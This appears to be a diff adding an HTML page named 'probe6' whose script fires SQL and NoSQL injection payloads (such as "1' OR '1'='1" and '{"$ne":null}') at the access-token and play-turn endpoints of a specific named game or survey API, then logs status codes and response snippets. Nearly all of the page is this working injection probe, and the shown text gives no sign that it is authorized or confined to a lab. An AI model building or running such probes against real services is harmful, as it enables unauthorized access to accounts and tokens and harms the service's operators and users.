@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>probe6</title></head>
+<body><h1>probe6</h1><pre id="out">running</pre>
+<script>
+const out=document.getElementById('out'); const R=[];
+const API='https://cpm-surveyform.vps.com.vn/api/v1/';
+function rec(n,v){R.push(n+' = '+v); out.textContent=R.join('\n');}
+function to(ms){const c=new AbortController();setTimeout(()=>c.abort(),ms);return c.signal;}
+async function t(name,fn){try{rec(name,await fn());}catch(e){rec(name,'ERR '+e.name);}}
+(async()=>{
+  const inj=['1 OR 1=1',"1' OR '1'='1",'{"$ne":null}','{"$gt":""}','9223372036854775807','-1'];
+  for(const p of inj){
+    await t('acct['+p+']', async()=>{const r=await fetch(API+'access_token_stock',{method:'POST',headers:{'Content-Type':'text/plain'},body:JSON.stringify({game_id:'webview_minigame_stock',account_id:p,tracking_id:'1'}),signal:to(6000)});const x=await r.text();return r.status+' '+x.slice(0,80);});
+  }
+  for(const p of ["StockSanCup' OR '1'='1",'{"$ne":null}','StockSanCup;--']){
+    await t('gc['+p+']', async()=>{const r=await fetch(API+'get_playturn_stock',{method:'POST',headers:{'Content-Type':'text/plain'},body:JSON.stringify({game_id:'webview_minigame_stock',account_id:'1',game_code:p}),signal:to(6000)});const x=await r.text();return r.status+' '+x.slice(0,100);});
+  }
+  out.className='done'; document.title='DONE';
+})();
+</script></body></html>
